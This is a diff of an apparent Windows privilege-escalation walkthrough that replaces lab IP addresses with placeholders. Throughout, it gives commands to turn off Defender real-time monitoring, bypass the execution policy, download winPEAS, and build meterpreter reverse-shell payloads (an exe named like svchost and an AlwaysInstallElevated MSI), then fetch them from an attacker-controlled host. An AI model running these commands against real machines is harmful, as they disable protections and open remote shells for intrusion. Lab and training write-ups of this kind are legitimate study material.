@@ -16,7 +16,7 @@ ON KALI:<br>
 ON WIN: <br>
 ```
 Set-MpPreference -DisableRealtimeMonitoring $true 
-curl.exe http://10.0.17.39:8000/winPEAS.ps1 -o winPEAS.ps1 
+curl.exe http://<KALI_IP>:8000/winPEAS.ps1 -o winPEAS.ps1 
 Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser
 .\winPEAS.ps1 | Tee-Object -FilePath winpeas_output_[name].txt
 ```
@@ -56,10 +56,9 @@ Windows IP: 10.0.17.56<br>
 
 ### Creating a regular 64 bit exe for Startup folder as well as a MSI for AlwaysInstallElevated.
 ```
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.39 LPORT=4444 -f exe > svchost64.exe
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.39 LPORT=4444 -f msi > elevate.msi
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=PORT-f exe > svchost64.exe
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=PORT-f msi > elevate.msi
 ```
-IP=Kali's IP<br>
 PORT=your port of choice, probably 4444
 Set up another connection and curl the files:<br>
 KALI:<br>
@@ -68,8 +67,8 @@ python3 -m http.server 8000
 ```
 WINDOWS:<br>
 ```
-curl.exe http://10.0.17.39:8000/svchost.exe -o svchost64.exe
-curl.exe http://10.0.17.39:8000/missing.exe -o elevate.msi
+curl.exe http://<KALI_IP>:8000/svchost.exe -o svchost64.exe
+curl.exe http://<KALI_IP>:8000/missing.exe -o elevate.msi
 ```
 Now back on Kali, open msf console:
 ```
